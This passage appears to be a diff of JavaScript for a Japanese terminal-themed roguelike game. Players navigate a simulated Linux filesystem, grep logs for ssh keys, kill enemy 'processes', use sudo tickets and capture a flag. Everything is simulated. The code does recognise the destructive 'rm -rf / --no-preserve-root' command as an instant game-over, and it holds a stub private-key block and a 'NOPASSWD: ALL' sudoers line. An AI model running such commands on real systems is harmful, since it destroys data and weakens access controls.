+  const mine=G.cwd.children.concat(G.home.children).find(c=>c.kind==='key'&&c.host===H.next);
+  if(mine){
+    const hid=mine.name[0]==='.'&&mine.parent===G.cwd;
+    return [hid?'鍵はこの場所にある。見えないなら隠しファイルかもしれない。':'鍵はもう手の届くところにある。あとは次のホストへ渡るだけ。',
+      '`ssh '+H.next+'` で次のホストへ進む。鍵 '+mine.name+' は'+(mine.parent===G.home?'ホームにある。':hid?'隠しファイルとしてここにある（`ls -a` で見える）。':'ここにある。')];
+  }
+  if(G.floor===1&&!G.tut.ls) return ['まずは周りを見るところから。','`ls` と打って Enter。今いる場所にあるものが見える。'];
+  if(!G.tut.know) return ['次のホストへ進むには鍵 '+H.next+'.pem が要る。ありかは、このホストのログ（/var/log の下）に書かれている。','`grep key /var/log/syslog` で、鍵について書かれた行だけを抜き出す。'];
+  if(K&&K.mode==='archive'&&K.node.parent.children.includes(K.node)){
+    if(G.cwd===K.dir) return ['鍵はここにあるアーカイブの中。tar で展開できる。','`tar -xf '+K.node.name+'` で展開する。'];
+    return ['ログの行に書かれたパスが目的地。鍵はアーカイブに入っている。','`cd '+pathStr(K.dir)+'` で移動する。鍵は '+K.node.name+' の中。'];
+  }
+  if(K&&K.mode==='keeper'&&H.procs.includes(K.proc))
+    return ['鍵はあるプロセスが握っている。ログに PID と居場所が書かれている。','`cd '+pathStr(K.proc.dir)+'` で乗り込み、'+tag(K.proc)+' を倒す。手強いので `kill -9`、`kill -STOP`、あれば `sudo kill` を使う。'];
+  let k=null; (function rec(n){ if(n.kind==='key'&&n.host===H.next) k=n; if(n.children&&!n.locked) n.children.forEach(rec); })(H.root);
+  if(k) return ['ログの行末にあるパスが鍵の場所。そこへ移動する。'+(k.name[0]==='.'?'普通の ls では見えないかもしれない。':''),'`cd '+pathStr(k.parent)+'` で移動する（途中まで打って Tab を押すと補完できる）。'];
+  return ['鍵が見当たらない。ファイルを名前で探すコマンドがある。','`find / -name "*.pem"` で探す。消してしまったなら `reboot -f` でやり直す。'];
+}
+function idle(){   // しばらく入力がないとき UI から呼ばれる
+  if(G.over||G.tut.off||G.tut.level>=2) return null;
+  G.tut.level++;
+  return hintSegs(G.tut.level);
+}
+
+/* ---------- 読み取り共通 ---------- */
+function readFile(node,cmd,label){
+  if(node.kind==='archive'){ err(cmd+': '+label+': バイナリファイルです（tar -tf で中身を確認、tar -xf で展開）'); return null; }
+  if(node.kind==='flag'){
+    if(bossAlive()){ err(cmd+': '+label+': '+EMSG.perm); hint('rootkit がこのファイルをロックしている。'); return null; }
+    E.win=true;
+    return ['FLAG{y0u_4r3_r00t_'+G.seed.toString(16)+'}'];
+  }
+  if(node.kind==='ticket'){ E.tickets.push(node); return [USER+' ALL=(ALL) NOPASSWD: ALL','# 一回限りの sudo 許可証']; }
+  if(node.kind==='script') return scriptLines(node);
+  if(node.kind==='key') return ['-----BEGIN OPENSSH PRIVATE KEY-----','b3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAABFwAAAAdzc2gtcn','# '+node.host+' に入るための秘密鍵','-----END OPENSSH PRIVATE KEY-----'];
+  return node.lines||[];
+}
+function procFile(parts,cmd,label){   // /proc/PID/{status,cmdline,cwd}
+  const pr=G.host.procs.find(x=>String(x.pid)===parts[1]);
+  const self=String(G.pid)===parts[1];
+  if(!pr&&!self){ err(cmd+': '+label+': '+EMSG.noent); return null; }
+  if(parts.length===2){ err(cmd+': '+label+': '+EMSG.isdir); return null; }
+  if(parts.length>3||!['status','cmdline','cwd'].includes(parts[2])){ err(cmd+': '+label+': '+EMSG.noent); return null; }
+  if(self){
+    if(parts[2]==='cmdline') return ['bash'];
+    if(parts[2]==='cwd') return [pathStr(G.cwd)];
+    return ['Name:\tbash','State:\tR (running)','HP:\t'+G.hp+'/'+G.maxhp,'Cwd:\t'+pathStr(G.cwd)];
+  }
+  if(parts[2]==='cmdline') return [pr.name];
+  if(parts[2]==='cwd') return [pathStr(pr.dir)];
+  return ['Name:\t'+pr.name,'State:\t'+(pr.stun>0?'T (stopped)':pr.alerted?'R (running)':'S (sleeping)'),'HP:\t'+pr.hp+'/'+pr.maxhp,'ATK:\t'+pr.atk,'Cwd:\t'+pathStr(pr.dir),'# '+pr.def.info];
+}
+// ファイル引数 → 行配列（失敗時 null）。fail() と cost を処理する
+function readArg(arg,cmd){
+  const parts=norm(arg);
+  if(parts[0]==='proc'&&parts.length>=2){ const r=procFile(parts,cmd,arg); if(!r) fail(); else E.cost=Math.max(E.cost,1); return r; }
+  const r=resolve(arg);
+  if(r.err){ err(cmd+': '+arg+': '+EMSG[r.err]); fail(); return null; }
+  if(r.node.type==='dir'){ err(cmd+': '+arg+': '+EMSG.isdir); fail(); return null; }
+  const lines=readFile(r.node,cmd,arg);
+  if(!lines){ fail(); return null; }
+  if(!r.node.read){ r.node.read=true; mark(); }
+  E.cost=Math.max(E.cost,1);
+  return lines;
+}
+function splitFlags(args){ const flags=[], rest=[]; for(const a of args){ if(a.length>1&&a[0]==='-'&&isNaN(Number(a))) flags.push(a); else rest.push(a); } return {flags,rest,has:c=>flags.some(f=>!f.startsWith('--')&&f.includes(c))}; }
+function globRe(pat,ci){ return new RegExp('^'+pat.replace(/[.+^${}()|[\]\\]/g,'\\$&').replace(/\*/g,'.*').replace(/\?/g,'.')+'$',ci?'i':''); }
+
+/* ---------- ls 表示 ---------- */
+function nameSeg(n,label){
+  let cls='', nm=label||n.name;
+  if(n.type==='dir'){ cls='c-dir'; if(!label) nm+='/'; }
+  else if(n.kind==='script'&&n.exec) cls='c-exec';
+  else if(n.kind==='archive') cls='c-arc';
+  else if(n.kind==='key'||n.kind==='flag'||n.kind==='ticket') cls='c-key';
+  if(n.kind==='key'&&E) E.sawKey=true;
+  return [nm,cls];
+}
+function longSegs(n,label){
+  const perm=n.type==='dir'?(n.locked?'drwx------':'drwxr-xr-x'):n.kind==='key'?'-rw-------':n.kind==='flag'?'-r--------':(n.kind==='script'&&n.exec)?'-rwxr-xr-x':'-rw-r--r--';
+  const owner=inHome(n)?USER:'root';
+  const size=n.type==='dir'?4096:n.size;
+  return [[perm+' '+owner.padEnd(4)+' '+String(size).padStart(6)+' ','dim'],nameSeg(n,label)];
+}
+
+/* ---------- スクリプト実行 ---------- */
+function runScript(arg,via){
+  const r=resolve(arg);
+  if(r.err){ err('bash: '+arg+': '+EMSG[r.err]); return fail(); }
+  const f=r.node;
+  if(f.type==='dir'){ err('bash: '+arg+': '+EMSG.isdir); return fail(); }
+  if(f.kind!=='script'){ err('bash: '+arg+': 実行形式ではありません'); return fail(); }
+  if(via==='path'&&!f.exec){ err('bash: '+arg+': '+EMSG.perm); hint('実行権限がない。chmod +x '+arg+' するか、sh '+arg+' で直接実行する。'); return fail(); }
+  E.cost=1; mark();
+  detach(f);
+  if(f.infected){ ev(f.name+' はマルウェアに感染していた。4 ダメージ。','bad'); hurt(4,'感染した '+f.name); return; }
+  switch(f.effect){
+    case 'potion': { const b=G.hp; G.hp=Math.min(G.maxhp,G.hp+8); ev('HP が '+(G.hp-b)+' 回復した。（'+G.hp+'/'+G.maxhp+'）','good'); break; }
+    case 'elixir': G.hp=G.maxhp; ev('HP が全回復した。（'+G.hp+'/'+G.maxhp+'）','good'); break;
+    case 'patch': G.atk++; ev('パッチを適用した。ATK が '+G.atk+' になった。','good'); break;
+    case 'firewall': G.shield=7; ev('ファイアウォールを展開した。6ターンのあいだ被ダメージ半減。','good'); break;
+    case 'bomb': {
+      const ts=here();
+      if(!ts.length) ev('bomb.sh は空振りした。ここにプロセスはいない。','dim');
+      ts.forEach(t=>hit(t,8,false));
+      break;
+    }
+  }
+  ev(f.name+' は実行後に自己消去した。','dim');
+}
+
+/* ---------- コマンド ---------- */
+const CMDS={
+  hint(args){
+    if(args[0]==='off'){ G.tut.off=true; p('手が止まったときの自動ヒントを止めた。戻すには hint on。','dim'); return; }
+    if(args[0]==='on'){ G.tut.off=false; p('自動ヒントを有効にした。','dim'); return; }
+    G.tut.level=Math.min(2,G.tut.level+1);
+    E.out.push(hintSegs(G.tut.level));
+    if(G.tut.level<2) p('もっと具体的に知りたければ、もう一度 hint。','dim');
+  },
+  help(){
+    p('コマンド一覧（詳しくは man <command>）','head');
+    [['見る','ls  pwd  tree  cat  file  ps  status  free  df'],
+     ['動く','cd  ssh'],
+     ['戦う','kill  killall  sudo'],
+     ['道具','./script.sh  sh  chmod  mv  rm  tar'],
+     ['探す','find  grep  head  tail  wc  sort  uniq   （パイプ | が使える）'],
+     ['ほか','hint  man  history  echo  clear  reboot']].forEach(r=>pseg([['  '+r[0]+'  ','warn'],[r[1],'']]));
+    p('ターンを消費するのは cd / cat / kill / スクリプト実行 など。ls と ps は何度使ってもよい。','dim');
+    p('何をすればいいか迷ったら hint。','dim');
+  },
+  man(args){
+    const m=MAN[args[0]==='bash'||(args[0]||'').includes('/')?'sh':args[0]];
+    if(!args.length){ err('man: どのコマンドを調べますか？ 例: man kill'); return fail(); }
+    if(!m){ err('man: '+args[0]+' のマニュアルはありません'); return fail(); }
+    p(m[0],'head'); p('  '+m[1]);
+  },
+  pwd(){ p(pathStr(G.cwd)); },
+  whoami(){ p(USER); },
+  hostname(){ p(G.host.name); },
+  id(){ p('uid=1000('+USER+') gid=1000('+USER+') groups=1000('+USER+')'+(G.sudo>0?',27(sudo)':'')); },
+  echo(args){ p(args.join(' ')); },
+  date(){ p('Wed Dec  2 '+String(3+Math.floor(G.turns/60)).padStart(2,'0')+':'+String(G.turns%60).padStart(2,'0')+':00 JST 2026'); },
+  uptime(){ p('up '+G.turns+' turns,  1 user,  このホストでの滞在 '+G.host.turns+' ターン'); },
+  history(){ G.history.forEach((h,i)=>p(String(i+1).padStart(4)+'  '+h)); },
+  clear(){ E.clear=true; },
+  status(){
+    p(USER+'@'+G.host.name+'  '+G.floor+'F / '+FLOORS+'F','head');
+    p('  HP    '+G.hp+' / '+G.maxhp+(G.shield>0?'   （ファイアウォール 残り '+(G.shield)+' ターン）':''));
+    p('  ATK   '+G.atk);
+    p('  Lv    '+G.lv+'   （次のレベルまで経験値 '+(6*G.lv-G.xp)+'）');
+    p('  sudo  '+G.sudo+' 枚');
+    p('  ターン '+G.turns+'   撃破 '+G.kills);
+  },
+  free(){
+    p('              total        used        free','dim');
+    p('Mem(HP):'+String(G.maxhp).padStart(11)+String(G.maxhp-G.hp).padStart(12)+String(G.hp).padStart(12));
+  },
+  df(){
+    const n=G.home.children.length;
+    p('Filesystem      Files  Used Avail Use% Mounted on','dim');
+    p('nfs:/home/'+USER+'  '+String(QUOTA).padStart(5)+String(n).padStart(6)+String(QUOTA-n).padStart(6)+String(Math.round(n/QUOTA*100)).padStart(4)+'% /home/'+USER);
+  },
+  file(args){
+    if(!args.length){ err('usage: file <path>'); return fail(); }
+    for(const a of args){
+      const r=resolve(a);
+      if(r.err){ err('file: '+a+': '+EMSG[r.err]); fail(); continue; }
+      const n=r.node;
+      const t=n.type==='dir'?'directory':n.kind==='script'?'POSIX shell script, UTF-8 text'+(n.exec?' executable':''):n.kind==='archive'?'gzip compressed data (tar archive)':n.kind==='key'?'OpenSSH private key':'UTF-8 text';
+      p(a+': '+t);
+    }
+  },
+  ls(args){
+    const f=splitFlags(args), all=f.has('a'), long=f.has('l');
+    G.tut.ls=true;
+    const targets=f.rest.length?f.rest:['.'];
+    targets.forEach((t,ti)=>{
+      const parts=norm(t);
+      if(targets.length>1){ if(ti) p(''); p(t+':'); }
+      if(parts[0]==='proc'){
+        if(parts.length===1){ pseg(G.host.procs.map(x=>x.pid).concat([G.pid]).sort((a,b)=>a-b).reduce((a,x,i)=>{ if(i) a.push(['  ','']); a.push([String(x)+'/','c-dir']); return a; },[])); return; }
+        const pr=G.host.procs.find(x=>String(x.pid)===parts[1]);
+        if(parts.length===2&&(pr||String(G.pid)===parts[1])){ p('cmdline  cwd  status'); return; }
+        err('ls: '+t+': '+EMSG.noent); return fail();
+      }
+      const r=walk(parts);
+      if(r.err){ err('ls: '+t+': '+EMSG[r.err]); return fail(); }
+      const n=r.node;
+      if(n.type==='file'){ pseg(long?longSegs(n,t):[nameSeg(n,t)]); return; }
+      if(n.locked){ err("ls: ディレクトリ '"+t+"' を開くことができません: "+EMSG.perm); hint('sudo chmod +rx '+t+' で開けられる。'); return fail(); }
+      if(!n.seen) mark();
+      n.seen=true;
+      const kids=n.children.filter(c=>all||c.name[0]!=='.').sort((a,b)=>a.name.replace(/^\./,'').localeCompare(b.name.replace(/^\./,'')));
+      if(long){
+        if(all){ pseg([['drwxr-xr-x '+(inHome(n)?USER:'root')+'   4096 ','dim'],['./','c-dir']]); pseg([['drwxr-xr-x root   4096 ','dim'],['../','c-dir']]); }
+        kids.forEach(k=>pseg(longSegs(k)));
+        if(!kids.length&&!all) p('合計 0','dim');
+      } else {
+        const segs=[];
+        if(all){ segs.push(['./','c-dir'],['  ',''],['../','c-dir']); }
+        kids.forEach(k=>{ if(segs.length) segs.push(['  ','']); segs.push(nameSeg(k)); });
+        if(segs.length) pseg(segs);
+      }
+    });
+  },
+  cd(args){
+    let t=args[0];
+    if(t===undefined) t='~';
+    if(t==='-'){ if(!G.prev||G.prev.locked||!pathParts(G.prev).length&&G.prev!==G.host.root){ err('bash: cd: OLDPWD が設定されていません'); return fail(); } t=pathStr(G.prev); p(t); }
+    const parts=norm(t);
+    if(parts[0]==='proc'){ err('bash: cd: '+t+': 仮想ファイルシステムには入れない（ls /proc と cat /proc/<PID>/status は使える）'); return fail(); }
+    const r=walk(parts);
+    if(r.err){ err('bash: cd: '+t+': '+EMSG[r.err]); return fail(); }
+    const n=r.node;
+    if(n.type!=='dir'){ err('bash: cd: '+t+': '+EMSG.notdir); return fail(); }
+    if(n.locked){ err('bash: cd: '+t+': '+EMSG.perm); hint('鍵がかかっている。sudo chmod +rx '+t+' で開けられる。'); return fail(); }
+    if(n===G.cwd) return;
+    for(const pr of here()){
+      if(G.over) return;
+      if(pr.alerted&&pr.stun<=0&&chance(0.4)){ ev('背を向けた隙に——','dim'); attack(pr); }
+    }
+    if(G.over) return;
+    if(!n.visited) mark();
+    G.prev=G.cwd; G.cwd=n; n.visited=true; E.cost=1;
+    const ps=here().filter(x=>!x.hidden);
+    if(ps.length) ev('プロセスの気配: '+ps.map(tag).join('  '),'warn');
+    if(here().some(x=>x.hidden)) ev('……何かに見られている気がする。','dim');
+  },
+  cat(args,ctx){
+    if(!args.length){ if(ctx.stdin){ ctx.stdin.forEach(l=>p(l)); return; } err('usage: cat <file>'); return fail(); }
+    for(const a of args){ const lines=readArg(a,'cat'); if(lines) lines.forEach(l=>p(l)); }
+  },
+  less(args,ctx){ CMDS.cat(args,ctx); },
+  more(args,ctx){ CMDS.cat(args,ctx); },
+  head(args,ctx){ headTail(args,ctx,'head'); },
+  tail(args,ctx){ headTail(args,ctx,'tail'); },
+  wc(args,ctx){
+    const f=splitFlags(args);
+    let lines=ctx.stdin;
+    if(f.rest.length){ lines=readArg(f.rest[0],'wc'); if(!lines) return; }
+    if(!lines){ err('usage: wc [-l] <file>'); return fail(); }
+    const w=lines.join(' ').split(/\s+/).filter(Boolean).length, c=lines.join('\n').length;
+    p(f.has('l')?String(lines.length)+(f.rest[0]?' '+f.rest[0]:''):String(lines.length).padStart(4)+String(w).padStart(6)+String(c).padStart(7)+(f.rest[0]?' '+f.rest[0]:''));
+  },
+  sort(args,ctx){
+    const f=splitFlags(args);
+    let lines=ctx.stdin;
+    if(f.rest.length){ lines=readArg(f.rest[0],'sort'); if(!lines) return; }
+    if(!lines){ err('usage: sort [-r] <file>'); return fail(); }
+    lines=lines.slice().sort(); if(f.has('r')) lines.reverse();
+    lines.forEach(l=>p(l));
+  },
+  uniq(args,ctx){
+    let lines=ctx.stdin;
+    if(args.length){ lines=readArg(args[0],'uniq'); if(!lines) return; }
+    if(!lines){ err('usage: uniq <file>'); return fail(); }
+    lines.filter((l,i)=>i===0||l!==lines[i-1]).forEach(l=>p(l));
+  },
+  grep(args,ctx){
+    const f=splitFlags(args);
+    const pat=f.rest[0], files=f.rest.slice(1);
+    if(pat===undefined){ err('usage: grep [-i] [-n] [-v] [-c] [-r] <pattern> [file]'); return fail(); }
+    let re;
+    const src=pat.replace(/\\([|()])/g,'$1');   // grep の基本正規表現 \| \( \) を読み替える
+    try{ re=new RegExp(src,f.has('i')?'gi':'g'); }catch(e){ re=new RegExp(pat.replace(/[.*+?^${}()|[\]\\]/g,'\\$&'),f.has('i')?'gi':'g'); }
+    const inv=f.has('v'), num=f.has('n'), cnt=f.has('c');
+    let total=0;
+    const scan=(lines,prefix)=>{
+      let c=0;
+      lines.forEach((l,i)=>{
+        re.lastIndex=0;
+        const m=re.test(l);
+        if(m===inv) return;
+        c++; if(cnt) return;
+        const segs=[]; if(prefix) segs.push([prefix+':','dim']); if(num) segs.push([(i+1)+':','dim']);
+        if(inv) segs.push([l,'']);
+        else { let last=0; re.lastIndex=0; let mm; while((mm=re.exec(l))){ if(mm[0]===''){ re.lastIndex++; continue; } if(mm.index>last) segs.push([l.slice(last,mm.index),'']); segs.push([mm[0],'c-hit']); last=mm.index+mm[0].length; } if(last<l.length) segs.push([l.slice(last),'']); }
+        pseg(segs);
+      });
+      if(cnt) p((prefix?prefix+':':'')+c);
+      total+=c;
+    };
+    if(f.has('r')||f.has('R')){
+      const start=files[0]||'.';
+      const r=resolve(start);
+      if(r.err){ err('grep: '+start+': '+EMSG[r.err]); return fail(); }
+      E.cost=Math.max(E.cost,2);
+      const rec=(n,label)=>{
+        if(n.type==='file'){ if(n.kind==='archive'||n.kind==='flag'||n.kind==='ticket') return; const save=E.tickets.length; const lines=readFile(n,'grep',label); E.tickets.length=save; if(lines) scan(lines,label); return; }
+        if(n.virtual) return;
+        if(n.locked){ err('grep: '+label+': '+EMSG.perm); return; }
+        n.children.forEach(c=>rec(c,(label==='/'?'':label)+'/'+c.name));
+      };
+      rec(r.node,start.replace(/\/+$/,'')||'/');
+    } else if(files.length){
+      files.forEach(fl=>{ const lines=readArg(fl,'grep'); if(lines) scan(lines,files.length>1?fl:''); });
+    } else if(ctx.stdin){ scan(ctx.stdin,''); }
+    else { err('grep: 検索するファイルを指定するか、パイプで渡す。例: grep key /var/log/syslog'); return fail(); }
+    if(!total) fail();
+  },
+  find(args){
+    let start='.', name=null, type=null, ci=false;
+    for(let i=0;i<args.length;i++){
+      const a=args[i];
+      if(a==='-name'||a==='-iname'){ name=args[++i]; ci=a==='-iname'; }
+      else if(a==='-type'){ type=args[++i]; }
+      else if(a[0]==='-'){ err('find: 未対応の述語です: '+a+'（使えるのは -name と -type）'); return fail(); }
+      else start=a;
+    }
+    const r=resolve(start);
+    if(r.err){ err("find: '"+start+"': "+EMSG[r.err]); return fail(); }
+    if(name===undefined||type===undefined){ err('find: 引数が足りません'); return fail(); }
+    const re=name!==null?globRe(name,ci):null;
+    E.cost=2;
+    const base=start.replace(/\/+$/,'')||'/';
+    const rec=(n,label)=>{
+      const ok=(!re||re.test(n.name||'/'))&&(!type||(type==='d'?n.type==='dir':n.type==='file'));
+      if(ok) pseg([nameSeg(n,label)]);
+      if(n.type!=='dir'||n.virtual) return;
+      if(n.locked){ err("find: '"+label+"': "+EMSG.perm); return; }
+      if(!n.seen) mark();
+      n.seen=true;
+      n.children.forEach(c=>rec(c,(label==='/'?'':label)+'/'+c.name));
+    };
+    rec(r.node,base);
+    ev('（走査に 2 ターンかかった）','dim');
+  },
+  tree(){
+    const root=G.host.root;
+    pseg([['/','c-dir'],[G.cwd===root?'   <- 現在地':'','warn']]);
+    const rec=(d,prefix)=>{
+      if(!(d.visited||d.seen)||d.locked) return;
+      const kids=d.children.filter(c=>c.type==='dir'&&!c.virtual);
+      kids.forEach((k,i)=>{
+        const last=i===kids.length-1;
+        const note=k===G.cwd?'   <- 現在地':k.locked?'   [locked]':k.visited?'':'   (未踏)';
+        pseg([[prefix+(last?'└── ':'├── '),'dim'],[k.name+'/','c-dir'],[note,k===G.cwd?'warn':'dim']]);
+        rec(k,prefix+(last?'    ':'│   '));
+      });
+    };
+    rec(root,'');
+  },
+  ps(args){
+    const all=args.some(a=>/^-?(aux|ax|ef|e|A|a|x)$/.test(a));
+    const list=(all?G.host.procs:here()).filter(x=>!x.hidden);
+    pseg([['  PID STAT    HP  ATK COMMAND'+(all?'       CWD':''),'dim']]);
+    pseg([[String(G.pid).padStart(5)+' R    '+String(G.hp).padStart(3)+'/'+String(G.maxhp).padEnd(3)+String(G.atk).padStart(3)+' bash (あなた)'+(all?' '+pathStr(G.cwd):''),'good']]);
+    list.slice().sort((a,b)=>a.pid-b.pid).forEach(x=>{
+      const st=x.stun>0?'T':x.name==='zombie'?'Z':x.alerted?'R':'S';
+      pseg([[String(x.pid).padStart(5)+' '+st+'    '+String(x.hp).padStart(3)+'/'+String(x.maxhp).padEnd(3)+String(x.atk).padStart(3)+' '+(all?x.name.padEnd(13):x.name),x.dir===G.cwd?'bad':''],[all?' '+pathStr(x.dir):'','dim']]);
+    });
+    if(!all&&!list.length) p('（ここに敵対プロセスはいない）','dim');
+  },
+  top(){ CMDS.ps(['aux']); },
+  kill(args,ctx){
+    const SIG={'9':'KILL','KILL':'KILL','15':'TERM','TERM':'TERM','1':'TERM','HUP':'TERM','2':'TERM','INT':'TERM','3':'TERM','QUIT':'TERM','19':'STOP','STOP':'STOP','17':'STOP','TSTP':'STOP','20':'STOP','18':'CONT','CONT':'CONT'};
+    let sig='TERM'; const pids=[];
+    for(let i=0;i<args.length;i++){
+      const a=args[i];
+      if(a==='-l'){ p(' 9) SIGKILL  15) SIGTERM  18) SIGCONT  19) SIGSTOP'); return; }
+      let s=null;
+      if(a==='-s') s=args[++i]; else if(a[0]==='-') s=a.slice(1);
+      if(s!==null){ const k=SIG[String(s||'').toUpperCase().replace(/^SIG/,'')]; if(!k){ err('bash: kill: '+s+': 無効なシグナル指定です'); return fail(); } sig=k; continue; }
+      pids.push(a);
+    }
+    if(!pids.length){ err('kill: 使用法: kill [-9|-STOP|-CONT] <PID>'); return fail(); }
+    if(pids.length>1){ err('kill: 一度に狙えるのは 1 プロセスだけ。まとめて叩くなら killall <name>'); return fail(); }
+    const pid=pids[0];
+    if(!/^\d+$/.test(pid)){ err('bash: kill: '+pid+': 引数はプロセス ID でなければなりません'); hint('PID は ps で確認できる。'); return fail(); }
+    if(pid===String(G.pid)){ err('kill: 自分のシェルを終了させるのはやめておこう'); return fail(); }
+    const pr=G.host.procs.find(x=>String(x.pid)===pid);
+    if(!pr){ err('bash: kill: ('+pid+') - そのようなプロセスはありません'); return fail(); }
+    if(pr.dir!==G.cwd){ err('kill: ('+pid+') - ここからは届かない。'+pr.name+' は '+pathStr(pr.dir)+' にいる'); return fail(); }
+    E.cost=1; pr.alerted=true;
+    if(sig==='STOP'){
+      if(pr.def.boss){ ev('rootkit は SIGSTOP を握りつぶした。','warn'); return; }
+      if(pr.stopped){ ev(tag(pr)+' にはもう SIGSTOP が効かない。','warn'); return; }
+      pr.stopped=true; pr.stun=4; mark(); ev(tag(pr)+' を停止させた。3ターン動けない。','good'); return;
+    }
+    if(sig==='CONT'){ pr.stun=0; ev(tag(pr)+' に SIGCONT を送った。……なぜ起こした？','dim'); return; }
+    if(ctx.sudo){
+      G.sudo--;
+      ev('sudo チケットを 1 枚使った。（残り '+G.sudo+'）','dim');
+      if(pr.def.boss){ hit(pr,12,false); return; }
+      pr.hidden=false; pr.hp=0; mark(); ev('root 権限の一撃。','good'); killProc(pr,false); return;
+    }
+    if(sig==='KILL'){ hit(pr,G.atk*2+ri(-1,1),true); return; }
+    let d=Math.max(1,G.atk+ri(-1,1));
+    if(pr.def.resist){ d=Math.max(1,Math.floor(d/2)); ev('zombie は SIGTERM をほとんど無視している。','dim'); }
+    hit(pr,d,false);
+  },
+  killall(args){
+    const name=args.filter(a=>a[0]!=='-')[0];
+    if(!name){ err('usage: killall <name>'); return fail(); }
+    const ts=here().filter(x=>x.name===name&&!x.hidden);
+    if(!ts.length){ err(name+': プロセスが見つかりません'); return fail(); }
+    E.cost=1;
+    ts.forEach(t=>{ t.alerted=true; let d=Math.max(1,G.atk-1); if(t.def.resist) d=Math.max(1,Math.floor(d/2)); hit(t,d,false); });
+  },
+  pkill(args){ CMDS.killall(args); },
+  chmod(args,ctx){
+    const rest=args.filter(a=>!/^-[Rvf]+$/.test(a));
+    if(rest.length<2){ err('usage: chmod <mode> <path>   例: chmod +x potion.sh'); return fail(); }
+    const mode=rest[0], t=rest[1];
+    let grant;
+    if(/^[0-7]{3,4}$/.test(mode)) grant=(parseInt(mode.slice(-3,-2),8)&1)===1;
+    else if(/^[ugoa]*[+\-=][rwx]+$/.test(mode)) grant=mode.includes('x')?!mode.includes('-'):null;
+    else { err("chmod: 無効なモード: '"+mode+"'"); return fail(); }
+    const r=resolve(t);
+    if(r.err){ err("chmod: '"+t+"' にアクセスできません: "+EMSG[r.err]); return fail(); }
+    const n=r.node;
+    if(n.type==='dir'){
+      if(!n.locked){ hint('chmod: '+t+' は既に開いている。'); return; }
+      if(!ctx.sudo){ err("chmod: '"+t+"' のパーミッションを変更中: 許可されていない操作です"); hint('所有者は root。sudo chmod +rx '+t+' が必要。'); return fail(); }
+      G.sudo--; n.locked=false; E.cost=1; mark();
+      ev('sudo チケットを 1 枚使った。（残り '+G.sudo+'） '+t+' の鍵が外れた。','good'); return;
+    }
+    if(n.kind==='flag'){ err("chmod: '"+t+"' のパーミッションを変更中: 許可されていない操作です"); return fail(); }
+    E.cost=1;
+    if(n.kind==='script'&&grant!==null){ if(grant&&!n.exec) mark(); n.exec=grant; ev(n.name+(grant?' に実行権限を付けた。':' の実行権限を外した。'),grant?'good':'dim'); }
+  },
+  sh(args){ if(!args.length){ err('usage: sh <script>'); return fail(); } runScript(args[0],'sh'); },
+  bash(args){ CMDS.sh(args); },
+  source(args){ CMDS.sh(args); },
+  mv(args){
+    const rest=args.filter(a=>a[0]!=='-');
+    if(rest.length!==2){ err('usage: mv <file> <dest>   例: mv potion.sh ~'); return fail(); }
+    const [s,d]=rest;
+    const rs=resolve(s);
+    if(rs.err){ err("mv: '"+s+"' を stat できません: "+EMSG[rs.err]); return fail(); }
+    const f=rs.node;
+    if(f.type==='dir'){ err('mv: ディレクトリは動かせない'); return fail(); }
+    if(f.kind==='flag'){ err("mv: '"+s+"' を移動できません: "+EMSG.perm); return fail(); }
+    const dparts=norm(d);
+    if(dparts[0]==='proc'){ err("mv: '"+d+"' に移動できません: 読み取り専用ファイルシステムです"); return fail(); }
+    let rd=walk(dparts), dir, name=f.name;
+    if(rd.err==='perm'){ err("mv: '"+d+"' に移動できません: "+EMSG.perm); return fail(); }
+    if(rd.node&&rd.node.type==='dir'){ dir=rd.node; if(dir.locked){ err("mv: '"+d+"' に移動できません: "+EMSG.perm); return fail(); } }
+    else if(rd.node){ if(rd.node===f) return; err("mv: '"+d+"' は既に存在する。別の名前を指定する"); return fail(); }
+    else {
+      const rp=walk(dparts.slice(0,-1));
+      if(rp.err||rp.node.type!=='dir'||rp.node.locked||!dparts.length){ err("mv: '"+d+"' に移動できません: "+EMSG[rp.err||'notdir']); return fail(); }
+      dir=rp.node; name=dparts[dparts.length-1];
+    }
+    if(dir.virtual){ err("mv: '"+d+"' に移動できません: 読み取り専用ファイルシステムです"); return fail(); }
+    if(dir!==f.parent&&child(dir,name)){ const m=name.match(/^(.*?)(\.[^.]+(?:\.gz)?)?$/); name=uniq(dir,m[1],m[2]||''); ev('同名のファイルがあるので '+name+' という名前で置いた。','dim'); }
+    if(dir===f.parent&&name!==f.name&&child(dir,name)){ err("mv: '"+name+"' は既に存在する"); return fail(); }
+    if(dir===G.home&&f.parent!==G.home&&G.home.children.length>=QUOTA){ err('mv: ディスククォータを超過しました（~ は '+QUOTA+' ファイルまで）'); return fail(); }
+    if(dir===G.home&&f.parent!==G.home) mark();
+    detach(f); f.parent=dir; f.name=name; dir.children.push(f); E.cost=1;
+  },
+  cp(){ err('cp: ディスククォータにより複製は禁止されています'); fail(); },
+  rm(args){
+    const f=splitFlags(args), rec=f.has('r')||f.has('R');
+    if(!f.rest.length){ err('usage: rm <file>'); return fail(); }
+    for(const a of f.rest){
+      const parts=norm(a);
+      if(!parts.length){
+        if(rec&&f.flags.includes('--no-preserve-root')){ E.cost=1; ev('ファイルシステムが足元から崩れていく……','bad'); hurt(9999,'rm -rf /'); return; }
+        err("rm: '/' に関して再帰的に操作することは危険です"); hint('rm: このフェイルセーフを上書きするには --no-preserve-root を使用してください'); fail(); continue;
+      }
+      const r=walk(parts);
+      if(r.err){ err("rm: '"+a+"' を削除できません: "+EMSG[r.err]); fail(); continue; }
+      if(r.node.type==='dir'){ err("rm: '"+a+"' を削除できません: ダンジョンの壁は壊せない"); fail(); continue; }
+      if(r.node.kind==='flag'){ err("rm: '"+a+"' を削除できません: "+EMSG.perm); fail(); continue; }
+      if(r.node.kind==='key') hint('（鍵を消してしまった。別の入手手段がなければ先へ進めない）');
+      detach(r.node); E.cost=1;
+    }
+  },
+  tar(args){
+    let flags='', file=null;
+    for(const a of args){ if(a[0]==='-'||(!flags&&/^[xtczvf]+$/.test(a))) flags+=a.replace(/-/g,''); else if(!file) file=a; }
+    if(!file||!/[xt]/.test(flags)){ err('usage: tar -xf <archive>（展開） / tar -tf <archive>（一覧）'); return fail(); }
+    const r=resolve(file);
+    if(r.err){ err('tar: '+file+': open できません: '+EMSG[r.err]); return fail(); }
+    const a=r.node;
+    if(a.type==='dir'||a.kind!=='archive'){ err('tar: '+file+': アーカイブではないようです'); return fail(); }
+    E.cost=1;
+    if(flags.includes('t')){ a.contains.forEach(c=>p(c.t==='key'?c.name:c.effect+'.sh')); return; }
